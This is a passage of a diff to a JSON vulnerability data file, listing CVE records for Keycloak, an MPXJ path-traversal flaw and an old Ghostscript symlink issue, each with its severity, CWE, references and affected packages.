+        "https://github.com/keycloak/keycloak/issues/50357",
+        "https://github.com/keycloak/keycloak/pull/50374",
+        "https://github.com/keycloak/keycloak/commit/6d61885f20ac59a2ff8b823fc9ed1f1ef1019951"
+      ],
+      "vulnerableProducts": [
+        "org.keycloak:keycloak-services maven"
+      ],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-65829",
+      "summary": "### Impact\nWhen reading a suitably crafted PRX or STX file, MPXJ can be made to write files to arbitrary locations in the file system.\n\n### Patches\nThis issue is addressed in MPXJ version 16.5.0.\n\n### Workarounds\nDo not read PRX or STX files from untrusted sources.",
+      "cvssScore": 5.3,
+      "severity": "Medium",
+      "published": "2026-09-22",
+      "modified": "2026-09-22",
+      "cwe": {
+        "cwe_id": "CWE-22",
+        "name": "Improper Limitation of a Pathname to a Restricted Directory ('Path Traversal')"
+      },
+      "references": [
+        "https://github.com/joniles/mpxj/security/advisories/GHSA-7952-gx68-cjqr",
+        "https://github.com/joniles/mpxj/commit/4347315afab1ef5a2907978a754fbc5b0ff58e6f",
+        "https://github.com/joniles/mpxj/releases/tag/v16.5.0",
+        "https://github.com/advisories/GHSA-7952-gx68-cjqr"
+      ],
+      "vulnerableProducts": [
+        "MPXJ.Net nuget",
+        "mpxj rubygems",
+        "mpxj pip",
+        "net.sf.mpxj nuget",
+        "net.sf.mpxj-for-csharp nuget"
+      ],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2000-1162",
+      "summary": "ghostscript before 5.10-16 allows local users to overwrite files of other users via a symlink attack.",
+      "cvssScore": 3.7,
+      "severity": "Low",
+      "published": "2001-01-09",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://distro.conectiva.com.br/atualizacoes/?id=a&anuncio=000343",
+        "http://www.calderasystems.com/support/security/advisories/CSSA-2000-041.0.txt",
+        "http://www.debian.org/security/2000/20001123",
+        "http://www.linux-mandrake.com/en/security/MDKSA-2000-074.php3",
+        "http://www.redhat.com/support/errata/RHSA-2000-114.html"
       ],
       "vulnerableProducts": [],
       "isExploited": false
